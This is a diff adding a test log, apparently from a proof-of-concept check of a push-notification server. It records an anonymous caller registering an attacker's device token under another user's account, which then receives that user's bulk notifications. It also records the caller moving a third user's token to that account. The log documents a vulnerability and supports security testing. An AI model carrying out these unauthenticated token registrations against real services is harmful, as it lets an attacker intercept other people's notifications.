@@ -1,0 +1,25 @@
+Firebase Admin initialized
+[reel] ffmpeg binary: ffmpeg
+== control: missing fields ==
+status 400 {"error":"Missing required fields: user_id, fcm_token, device_type"}
+== control: /send-bulk without credentials ==
+status 401
+== baseline send-bulk to B before attack ==
+Bulk notification to 1 users
+[audience] notif_audience_page missing — using table fallback (run the v2 migration)
+Notification complete: Success=1, Failure=0, Invalid=0
+status 200 {"success_count":1,"failure_count":0,"message":"Sent to 1 devices","invalid_tokens":[]}
+fcm sends: [{"kind":"fcm","m":"sendEachForMulticast","args":[{"notification":{"title":"Dummy alert","body":"for B"},"data":{},"android":{"priority":"high","notification":{"sound":"default","channelId":"match_updates","color":"#00FF00"}},"apns":{"headers":{"apns-priority":"10"},"payload":{"aps":{"sound":"default","badge":1}}},"tokens":["victim-device-token"]}]}]
+== attack: anonymous register under B ==
+Registered token for user 22222222-2222-4222-8222-222222222222
+status 201 {"message":"Token registered successfully"}
+rows for B: [{"user_id":"22222222-2222-4222-8222-222222222222","fcm_token":"victim-device-token","device_type":"android"},{"user_id":"22222222-2222-4222-8222-222222222222","fcm_token":"attacker-device-token","device_type":"android","created_at":"2026-12-03T14:31:49.480Z"}]
+== send-bulk to B after attack ==
+Bulk notification to 1 users
+Notification complete: Success=1, Failure=0, Invalid=0
+status 200 {"success_count":1,"failure_count":0,"message":"Sent to 1 devices","invalid_tokens":[]}
+fcm sends: [{"kind":"fcm","m":"sendEachForMulticast","args":[{"notification":{"title":"Dummy alert","body":"for B"},"data":{},"android":{"priority":"high","notification":{"sound":"default","channelId":"match_updates","color":"#00FF00"}},"apns":{"headers":{"apns-priority":"10"},"payload":{"aps":{"sound":"default","badge":1}}},"tokens":["victim-device-token","attacker-device-token"]}]}]
+== rebind: anonymous caller moves known token other-user-token from A to B ==
+Registered token for user 22222222-2222-4222-8222-222222222222
+status 201 {"message":"Token registered successfully"}
+rows: [{"user_id":"22222222-2222-4222-8222-222222222222","fcm_token":"victim-device-token"},{"user_id":"22222222-2222-4222-8222-222222222222","fcm_token":"other-user-token"},{"user_id":"22222222-2222-4222-8222-222222222222","fcm_token":"attacker-device-token"}]
